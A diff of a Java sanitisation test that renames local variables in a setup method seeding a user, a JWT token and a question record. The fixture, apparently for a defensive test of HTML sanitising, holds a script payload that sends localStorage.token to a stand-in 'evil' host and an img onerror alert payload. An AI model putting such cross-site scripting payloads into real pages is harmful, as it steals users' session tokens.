@@ -40,24 +40,24 @@ class QuestionContentSanitizeTest {
 
     @BeforeEach
     void setUp() {
-        AppUser u = new AppUser();
-        u.setUsername("sanitize_user");
-        u.setPasswordHash("x");
-        u.setRole("USER");
-        appUserMapper.insert(u);
-        userId = u.getId();
-        token = jwtUtil.generate(userId, u.getUsername(), "USER");
+        AppUser user = new AppUser();
+        user.setUsername("sanitize_user");
+        user.setPasswordHash("x");
+        user.setRole("USER");
+        appUserMapper.insert(user);
+        userId = user.getId();
+        token = jwtUtil.generate(userId, user.getUsername(), "USER");
 
-        Question q = new Question();
-        q.setSlug(SLUG);
-        q.setTitle("Sanitize Test");
-        q.setDifficulty(1);
-        q.setContentHtml("<p>正常题面</p><script>fetch('//evil/'+localStorage.token)</script>");
-        q.setInputFormat("<p>输入格式</p><img src=x onerror=\"alert(1)\">");
-        q.setOutputFormat("<p>输出格式</p>");
-        q.setConvertStatus("ok");
-        questionMapper.insert(q);
-        questionId = q.getId();
+        Question question = new Question();
+        question.setSlug(SLUG);
+        question.setTitle("Sanitize Test");
+        question.setDifficulty(1);
+        question.setContentHtml("<p>正常题面</p><script>fetch('//evil/'+localStorage.token)</script>");
+        question.setInputFormat("<p>输入格式</p><img src=x onerror=\"alert(1)\">");
+        question.setOutputFormat("<p>输出格式</p>");
+        question.setConvertStatus("ok");
+        questionMapper.insert(question);
+        questionId = question.getId();
     }
 
     @AfterEach
